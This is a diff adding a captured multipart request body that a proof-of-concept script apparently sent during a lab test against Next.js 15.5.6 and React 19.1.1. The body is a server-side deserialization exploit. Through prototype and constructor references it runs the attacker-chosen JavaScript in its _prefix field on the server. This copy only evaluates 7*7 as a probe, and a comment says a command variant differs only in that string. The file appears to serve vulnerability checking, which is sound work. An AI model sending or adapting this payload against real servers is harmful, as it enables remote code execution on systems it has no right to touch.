@@ -1,0 +1,16 @@
+# Exact multipart body sent by poc/react2shell_check.py --mode arith
+# (captured from the lab run against next 15.5.6 / react 19.1.1).
+# The cmd variant differs only in the _prefix string.
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="0"
+
+{"then": "$1:__proto__:then", "status": "resolved_model", "reason": -1, "value": "{\"then\": \"$B1337\"}", "_response": {"_prefix": "throw Object.assign(new Error('NEXT_REDIRECT'), {digest: String(7*7)});", "_chunks": "$Q2", "_formData": {"get": "$1:constructor:constructor"}}}
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="1"
+
+"$@0"
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="2"
+
+[]
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad--
